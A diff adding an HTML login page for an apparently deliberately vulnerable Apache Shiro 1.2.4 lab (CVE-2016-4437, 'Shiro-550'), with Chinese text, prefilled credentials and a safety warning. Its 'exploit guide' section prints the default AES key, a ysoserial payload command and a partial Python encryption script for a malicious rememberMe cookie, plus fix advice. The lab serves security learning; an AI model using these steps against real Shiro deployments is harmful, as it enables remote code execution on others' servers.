@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="zh-CN" xmlns:th="http://www.thymeleaf.org">
+<head>
+    <meta charset="UTF-8">
+    <title>CVE-2016-4437 漏洞学习 - 登录</title>
+    <style>
+        body { font-family: Arial, sans-serif; max-width: 500px; margin: 50px auto; padding: 20px; }
+        .warning { background: #fff3cd; border: 1px solid #ffc107; padding: 15px; border-radius: 5px; margin-bottom: 20px; }
+        .vuln-info { background: #f8d7da; border: 1px solid #dc3545; padding: 15px; border-radius: 5px; margin: 20px 0; }
+        .code { background: #f4f4f4; padding: 10px; border-radius: 3px; font-family: monospace; overflow-x: auto; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 8px; margin: 5px 0; }
+        button { padding: 10px 20px; background: #007bff; color: white; border: none; cursor: pointer; }
+        button:hover { background: #0056b3; }
+        .hint { color: #666; font-size: 0.9em; }
+    </style>
+</head>
+<body>
+    <h1>🔓 CVE-2016-4437 (Shiro-550) 学习</h1>
+    
+    <div class="warning">
+        <strong>⚠️ 安全警告</strong><br>
+        此应用故意配置了存在漏洞的 Shiro 1.2.4 版本和默认密钥，仅用于安全学习研究目的。
+        请勿在生产环境或未授权系统上使用！
+    </div>
+
+    <div th:if="${error}" style="color:red; margin-bottom: 10px;" th:text="${error}"></div>
+    
+    <form action="/doLogin" method="post">
+        <div>
+            <label>用户名：<input type="text" name="username" value="admin"></label>
+        </div>
+        <div>
+            <label>密码：<input type="password" name="password" value="admin123"></label>
+        </div>
+        <div>
+            <label>
+                <input type="checkbox" name="rememberMe" value="true" checked> 
+                记住我 <span class="hint">(勾选此选项生成 RememberMe Cookie，用于漏洞利用)</span>
+            </label>
+        </div>
+        <button type="submit">登录</button>
+    </form>
+
+    <div class="vuln-info">
+        <h3>📚 漏洞利用指南</h3>
+        <p><strong>漏洞名称：</strong>CVE-2016-4437 (Shiro-550)</p>
+        <p><strong>影响版本：</strong>Shiro &lt;= 1.2.4</p>
+        <p><strong>默认密钥：</strong><code class="code">kPH+bIxk5D2deZiIxcaaaA==</code></p>
+        
+        <h4>🔧 利用步骤：</h4>
+        <ol>
+            <li>使用 YSOSerial 生成 payload：</li>
+            <div class="code">
+java -jar ysoserial.jar CommonsCollections1 "calc.exe" > payload.bin
+            </div>
+            
+            <li>使用 Python 脚本加密并编码：</li>
+            <div class="code">import base64
+from Crypto.Cipher import AES
+
+key = base64.b64decode("kPH+bIxk5D2deZiIxcaaaA==")
+payload = open("payload.bin", "rb").read()
+
+# AES-128-CBC 加密
+# 需注意 padding 和 IV 的处理
+...
+rememberMe = base64.b64encode(encrypted)
+print(rememberMe.decode())</div>
+            
+            <li>发送恶意的 rememberMe Cookie 实现 RCE</li>
+        </ol>
+        
+        <h4>🛡️ 修复建议：</h4>
+        <ul>
+            <li>升级 Shiro 到 1.2.5 或更高版本</li>
+            <li>使用随机生成的密钥，而非硬编码密钥</li>
+            <li>禁用 RememberMe 功能（如不需要）</li>
+        </ul>
+    </div>
+
+    <p><a href="/">← 返回首页</a></p>
+</body>
+</html>
